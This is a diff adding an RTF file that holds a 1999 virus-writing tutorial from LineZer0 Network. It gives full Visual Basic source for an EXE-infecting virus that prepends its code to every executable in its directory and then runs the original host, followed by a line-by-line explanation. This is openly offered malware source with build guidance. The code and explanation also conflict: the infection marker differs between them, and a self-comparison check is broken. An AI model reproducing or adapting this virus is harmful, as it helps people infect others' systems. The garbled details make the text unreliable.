@@ -1,0 +1,278 @@
+{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
+{\colortbl\red0\green0\blue0;\red192\green192\blue192;}
+\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par 
+\par 
+\par                        VB Virus tutorial part #3 \tab \tab \tab   
+\par \tab \tab \tab     EXE Appenders\tab \tab \tab \tab   
+\par 
+\par 
+\par Now we get to the real thing... the EXE appending viruses. This is a simple
+\par not encrypted appending virus without any payload.
+\par 
+\par -=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-Cut here-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=
+\par 
+\par Option Explicit
+\par Private victim As String
+\par Private myarray() As Byte
+\par Private varray As Byte
+\par Private length As Long
+\par Private chck As String
+\par 
+\par Const size As Integer = 18432 
+\par 
+\par Private iResult As Long
+\par Private hProg As Long
+\par Private idProg As Long
+\par Private iExit As Long
+\par Const STILL_ACTIVE As Long = &H103
+\par Const PROCESS_ALL_ACCESS As Long = &H1F0FFF
+\par 
+\par Private Declare Function OpenProcess Lib "kernel32" _
+\par  (ByVal dwDesiredAccess As Long, ByVal bInheritHandle As Long, _
+\par  ByVal dwProcessId As Long) As Long
+\par Private Declare Function GetExitCodeProcess Lib "kernel32" _
+\par  (ByVal hProcess As Long, lpExitCode As Long) As Long
+\par Private Declare Function CloseHandle Lib "kernel32" _
+\par  (ByVal hObject As Long) As Long
+\par 
+\par Private Sub Form_Load()
+\par 
+\par On Error Resume Next
+\par 
+\par Dim I As Long
+\par Dim Free
+\par Free = FreeFile
+\par     
+\par On Error GoTo Fin 
+\par 
+\par Open App.Path & "\\" & App.EXEName & ".exe" For Binary Access Read As #Free
+\par myarray = Space$(size)
+\par Get #1, 1, myarray
+\par Close #Free
+\par         
+\par victim = Dir(App.Path & "\\" & "*.EXE")
+\par While victim <> ""
+\par           
+\par ' If the victim file, has the same directory and name as the file
+\par ' that is running - skip the next part
+\par If LCase(App.Path & "\\" & App.EXEName & ".exe") _
+\par  <> LCase(App.Path & "\\" & App.EXEName & ".exe") Then
+\par                 
+\par Open Victim For Binary Access Read As #Free
+\par varray = Space(LOF(Free)) ' Sets buffer up for the file data
+\par Get #1, 1, varray         ' Copy th file data into a variable
+\par Close #Free
+\par                 
+\par chck = Mid(varray, Len(varray)) ' Store the last character in the
+\par                                 ' victim file in CheckX
+\par                 
+\par If LCase(chck) <> "^" Then      ' if the character = X then the file has
+\par                                 ' already been infected, if not continue
+\par                                                     
+\par Open victim For Binary Access Write As #Free
+\par Put #Free, 1, myarray      ' Place our code in the front of the file
+\par Put #Free, size, varray    ' Follow it immediatley by the victims code
+\par Put #Free, LOF(Free) + 1, "^" 'Place an X at the end to show it's been
+\par                               'infected
+\par Close #Free                   'Thats how this virus got it's name!
+\par     
+\par End If
+\par Else
+\par End If
+\par 
+\par Victim = Dir()              ' Find the next file to infect
+\par Wend                        ' Go back to the start
+\par 
+\par Open App.Path & "\\" & App.EXEName & ".exe" For Binary Access Read As #Free
+\par length = (LOF(Free) - size)  ' Store the length of the current file minus
+\par                              ' the virus file size in the variable
+\par If Length > 0 Then           ' if it's more than 0, the file is infected,
+\par                              ' if not, this is the raw virus file
+\par myarray = Space(length)      ' Create buffer in variable, for the size of
+\par                              ' the file
+\par Get #Free, size, myarray     ' Get the old host data from out of this file
+\par Close #Free
+\par     
+\par Open App.Path & "\\" & App.EXEName & ".tut" For Binary Access Write As #Free
+\par Put #Free, , myarray        ' Place the old host data into a temporary file
+\par Close #Free
+\par         
+\par idProg = Shell(App.Path & "\\" & App.EXEName & ".tut", vbNormalFocus) 
+\par ' Run the old host code
+\par hProg = OpenProcess(PROCESS_ALL_ACCESS, False, idProg)   
+\par ' Get it running application code number
+\par GetExitCodeProcess hProg, iExit
+\par 
+\par Do While iExit = STILL_ACTIVE   ' Wait untill the program is shut down
+\par DoEvents
+\par GetExitCodeProcess hProg, iExit
+\par Loop
+\par On Error Resume Next
+\par Kill App.Path & "\\" & App.EXEName & ".tut"  ' Delete the old host code
+\par 
+\par Else
+\par Close #Free
+\par End If
+\par End
+\par Fin:
+\par End Sub
+\par 
+\par -=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-Cut here-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=
+\par 
+\par Now lets go over it part by part:
+\par 
+\par  Option Explicit
+\par  Private victim As String
+\par  Private myrray() As Byte
+\par  Private varray As Byte
+\par  Private length As Long
+\par  Private chck As String
+\par  Const size As Integer = 18432 
+\par 
+\par Here we define  the variables that we will use,  the " myarray() " variable
+\par holds tha binary code of the virus,  the "victim" variable holds the victim
+\par file's name and the "mysize" variable holds the size of the virus. You will
+\par need to  change the number  to the size of your virus.  The length variable
+\par holds the running file's length and the chck variable will be used to check
+\par if we have already infected the file.
+\par 
+\par  Private iResult As Long
+\par  Private hProg As Long
+\par  Private idProg As Long
+\par  Private iExit As Long
+\par  Const STILL_ACTIVE As Long = &H103
+\par  Const PROCESS_ALL_ACCESS As Long = &H1F0FFF
+\par  Private Declare Function OpenProcess Lib "kernel32" _
+\par   (ByVal dwDesiredAccess As Long, ByVal bInheritHandle As Long, _
+\par   ByVal dwProcessId As Long) As Long
+\par  Private Declare Function GetExitCodeProcess Lib "kernel32" _
+\par   (ByVal hProcess As Long, lpExitCode As Long) As Long
+\par  Private Declare Function CloseHandle Lib "kernel32" _
+\par   (ByVal hObject As Long) As Long
+\par 
+\par These are the variables,  constants and declarations  that we will  use for
+\par process checking.
+\par 
+\par  Private Sub Form_Load()
+\par  On Error Resume Next
+\par 
+\par We open the sub we will use (Form_Load), and we put our error handle there.
+\par 
+\par  Dim Free
+\par  Free = FreeFile
+\par 
+\par This is a good idea taken by the y2k virus. This will rid you of read/write
+\par errors because it will open free file.
+\par 
+\par  On Error GoTo Fin
+\par 
+\par This is our error handler. If there is an error it will ignore all code and
+\par go to the Fin marker which is the end.
+\par 
+\par  Open App.Path & "\\" & App.EXEName & ".exe" For Binary Access Read As #Free
+\par  myarray = Space$(size)
+\par  Get #1, 1, myarray
+\par  Close #Free
+\par 
+\par Now we get the binary  code out of our virus and we store it in " myarray "
+\par variable.
+\par 
+\par  victim = Dir(App.Path & "\\" & "*.EXE")
+\par  While victim <> ""
+\par           
+\par  If LCase(App.Path & "\\" & App.EXEName & ".exe") _
+\par   <> LCase(App.Path & "\\" & App.EXEName & ".exe") Then
+\par 
+\par If our victim file is the same as the one running,  same directory and same
+\par name, we do not infect.
+\par                 
+\par  Open Victim For Binary Access Read As #Free
+\par  varray = Space(LOF(Free))
+\par  Get #1, 1, varray
+\par  Close #Free
+\par            
+\par We get the binary code from our victim file and store it in the varray var-
+\par iable.
+\par    
+\par  chck = Mid(varray, Len(varray))
+\par                 
+\par We store the  last character  of the victim file  in the chck  variable for
+\par later use of infection checking.                
+\par 
+\par  If LCase(chck) <> "t" Then
+\par 
+\par If the last  character isn't " t " then it means that  its not infected  so
+\par continue.
+\par                                                   
+\par  Open victim For Binary Access Write As #Free
+\par  Put #Free, 1, myarray
+\par  Put #Free, size, varray
+\par  Put #Free, LOF(Free) + 1, "t"
+\par  Close #Free
+\par 
+\par  End If
+\par  Else
+\par  End If
+\par 
+\par Now we write  our virus code first  and then the original  file code in the
+\par file and we also include the "t" character to mark it as infected.
+\par 
+\par  Victim = Dir()
+\par  Wend
+\par 
+\par This find the next file to infect and redoes the whole routine.
+\par 
+\par  Open App.Path & "\\" & App.EXEName & ".exe" For Binary Access Read As #Free
+\par  length = (LOF(Free) - size)
+\par  If Length > 0 Then
+\par  myarray = Space(length)
+\par  Get #Free, size, myarray
+\par  Close #Free
+\par     
+\par Now we get the file's size minus the virus,  if it isn't 0 it means that it
+\par is infected.
+\par 
+\par  Open App.Path & "\\" & App.EXEName & ".tut" _
+\par   For Binary Access Write As #Free
+\par  Put #Free, , myarray ' Place the old host data into a temporary file
+\par  Close #Free
+\par         
+\par We put the host data in a file we make. A temporary file.
+\par 
+\par  idProg = Shell(App.Path & "\\" & App.EXEName & ".tut", vbNormalFocus)
+\par  hProg = OpenProcess(PROCESS_ALL_ACCESS, False, idProg)
+\par  GetExitCodeProcess hProg, iExit
+\par 
+\par Now we run the original host program.
+\par 
+\par  Do While iExit = STILL_ACTIVE   ' Wait untill the program is shut down
+\par  DoEvents
+\par  GetExitCodeProcess hProg, iExit
+\par Loop
+\par 
+\par Wait for the program to be terminated.
+\par 
+\par  On Error Resume Next
+\par  Kill App.Path & "\\" & App.EXEName & ".tut"  ' Delete the old host code
+\par 
+\par  Else
+\par 
+\par  End If
+\par 
+\par  End
+\par 
+\par  Fin:
+\par 
+\par  End Sub
+\par 
+\par Now we delete the temporary file and then we close our sub.
+\par 
+\par For any  comments and / or suggestions,  even if it  is bad e - mail me  at
+\par [PAiN]@cypria.com.
+\par 
+\par From [PAiN] (formally known as PhreakX).
+\par 
+\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par }
+ 
